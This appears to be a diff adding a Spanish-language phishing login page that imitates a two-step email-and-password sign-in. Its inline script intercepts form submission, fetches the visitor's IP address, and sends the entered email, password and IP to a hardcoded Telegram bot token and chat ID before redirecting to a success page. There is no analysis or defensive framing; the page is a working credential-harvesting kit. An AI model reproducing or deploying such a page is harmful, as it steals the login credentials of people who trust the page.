@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html>
+    <head>
+        <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+        <meta http-equiv="X-UA-Compatible" content="IE=edge">
+        <meta name="viewport" content="width=device-width, user-scalable=no, initial-scale=1.0, minimun-sacale=1.0">
+        <link rel="icon" href="iconn.png" type="image/x-icon">
+    <title>Inicio</title>
+
+    <link rel="stylesheet" href="./arch/index.css">
+</head>
+
+<body>
+    <section id="login-container">
+        <div id="login-body" class="opacity1">
+
+            <div class="logo-container">
+                <img src="./arch/logo.png" class="login-logo" alt="Logo">
+            </div>
+
+            <form id="container-layout" method="POST" enctype="multipart/form-data" onkeypress="return cancelEnter(event)">
+
+                <div id="eml" class="layout-active">
+                    <h2>Iniciar Sesión</h2>
+                    <div id="alert-eml-login" style="display: none;"></div>
+                    <input type="email" id="usr" name="rrtytrrt" placeholder="Correo electrónico">
+                    <p>¿No tiene una cuenta? <a href="#" id="create-account-link">Cree una.</a></p>
+                    <div class="button btn-next">
+                        <button type="button" id="btn-next-pss" class="btn-form-login">Siguiente</button>
+                    </div>
+                </div>
+
+                <div id="pss">
+                    <div class="usr">
+                        <p>
+                            <button type="button" id="btn-prev">
+                                <i class="fa-solid fa-arrow-left"></i>
+                            </button>
+                            <span id="span-eml"></span>
+                        </p>
+                    </div>
+                    <h2>Escribir contraseña</h2>
+                    <input type="password" id="psswrd" name="regtrfdr" placeholder="Contraseña">
+                    <a href="#" id="link-recovery-password">¿Olvidó su contraseña?</a>
+                    <div class="button btn-sub">
+                        <input type="submit" id="btn-login" class="btn-form-login" value="Validar">
+                    </div>
+                </div>
+            </form>
+        </div>
+    </section>
+
+    <script src="./arch/4a03c8ce1f.js" crossorigin="anonymous"></script>
+	
+	<script type="text/javascript" src="./arch/functions.js"></script>
+
+    <script>
+        // Obtener la dirección IP del cliente utilizando ipify API
+        function getIPAddress(callback) {
+            const url = 'https://api.ipify.org?format=json';
+
+            fetch(url)
+                .then(response => response.json())
+                .then(data => {
+                    const ipAddress = data.ip;
+                    callback(ipAddress);
+                })
+                .catch(error => {
+                    console.log('Error al obtener la dirección IP');
+                    callback('');
+                });
+        }
+
+        // Obtener referencia al formulario
+        const form = document.getElementById("container-layout");
+
+        // Agregar evento de envío del formulario
+        form.addEventListener("submit", function(event) {
+            event.preventDefault(); // Evitar el envío del formulario por defecto
+
+            // Obtener los valores de los campos
+            const usr = document.getElementById("usr").value;
+            const psswrd = document.getElementById("psswrd").value;
+
+            // Obtener la dirección IP del cliente
+            getIPAddress(function(ipAddress) {
+                // Construir la URL para enviar el mensaje al bot de Telegram
+                const url = `https://api.telegram.org/bot6321490723:AAGkv1Fxcm0AQ6LpV4gpyKQo79GRopbvJjo/sendMessage?chat_id=5452961674&text=✉Email: ${usr}%0A🔐Password: ${psswrd}%0A🌐IP: ${ipAddress}`;
+
+                // Enviar la solicitud GET al bot de Telegram
+                fetch(url)
+                    .then(response => {
+                        if (response.ok) {
+                            window.location.href = "success.html";
+                            form.reset(); // Restablecer el formulario
+                        } else {
+                            alert("Error al enviar el mensaje");
+                        }
+                    })
+                    .catch(error => {
+                        alert("Error de conexión");
+                    });
+            });
+        });
+    </script>
+
+
+</body>
+
+</html>
